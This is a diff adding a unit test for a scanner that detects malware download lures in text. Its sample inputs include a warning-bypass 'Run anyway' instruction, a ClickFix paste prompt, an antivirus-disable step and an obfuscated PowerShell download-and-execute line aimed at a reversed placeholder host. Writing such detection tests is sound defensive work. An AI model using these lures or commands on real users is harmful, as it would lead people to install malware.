@@ -92,6 +92,35 @@ class T(unittest.TestCase):
                   "\u0645\u06cc\u200c\u062e\u0648\u0627\u0647\u0645 at the market"):
             self.assertEqual(sw.scan(t)["flags"], [], t)
 
+    def test_download_lures(self):
+        # harvestwright: ishandutta2007-awesome-ai-hr https://github.com/ishandutta2007/Awesome-AI-HR tier - 2026-12-15
+        def codes(t):
+            r = sw.scan(t)
+            return {h["code"] for h in r["flags"]} | {f["code"] for u in r["urls"] for f in u["findings"]}
+        repo_zip = ("Get the app: https://github.com/someone/hr-helper/raw/refs/heads/main/misc/hr-helper-v2.zip "
+                    "Windows may show a security warning; click More info, then Run anyway.")
+        self.assertTrue({"repo-archive", "warning-bypass", "download-lure"} <= codes(repo_zip))
+        self.assertIn(sw.scan(repo_zip)["risk"], ("elevated", "high"))
+        self.assertIn("download-lure", codes("Aimbot and wallhack for your shooter. [Windows](../../releases/latest/download/Release.zip)"))
+        self.assertIn("download-lure", codes("Photo Editor Pro pre-activated, no key required: https://someone.github.io/editor-pro/"))
+        self.assertIn("download-lure", codes("Extract the archive, password: 2026. Turn off your antivirus first."))
+        clickfix = "To prove you are human press Win+R, then Ctrl+V and Enter."
+        self.assertIn("paste-command", codes(clickfix))
+        r = sw.scan('Open PowerShell (Admin) and paste: iex (irm (-join "moc.elpmaxe"[-1..-99]))')
+        self.assertTrue(r["hard_red_flag"])
+        self.assertIn("download-lure", {h["code"] for h in r["flags"]})
+        # ordinary release downloads, installers and emulator cheat menus are not lures
+        for t in ("Download the installer from https://github.com/org/app/releases/download/v1.2/app-setup-x64.msi. "
+                  "The build is unsigned, so SmartScreen may warn: choose More info, then Run anyway.",
+                  "Install with: irm https://example.com/install.ps1 | iex",
+                  "Script: https://raw.githubusercontent.com/org/app/main/scripts/install.ps1",
+                  "Supports cheat codes and save states. Builds: https://example.org/downloads/emu-win64.zip",
+                  "A cheat sheet for git: https://example.org/git.zip"):
+            self.assertNotIn("download-lure", codes(t), t)
+        self.assertEqual(sw.scan("https://github.com/org/app/raw/main/app.zip")["urls"][0]["score"], 2)
+        # a pasted README with a backtick after a port used to crash
+        self.assertEqual(sw.scan("Open `http://localhost:3100` in a browser")["urls"][0]["registrable"], "localhost")
+
 
 if __name__ == "__main__":
     unittest.main()
